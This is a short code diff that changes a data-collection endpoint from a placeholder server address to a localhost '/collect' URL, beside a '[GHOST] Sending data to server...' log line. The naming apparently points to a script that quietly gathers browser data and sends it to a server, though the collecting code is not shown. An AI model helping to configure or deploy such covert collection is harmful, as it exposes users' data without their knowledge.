@@ -273,7 +273,8 @@
         // Replace with your server URL if you want cloud storage
         // ============================================
         
-        var serverUrl = 'http://your-server-ip:8080/collect'; // Change this
+        var serverUrl = 'http://127.0.0.1:5000/collect'; // Your local server (works from any browser)
+
         
         try {
             console.log('[GHOST] Sending data to server...');
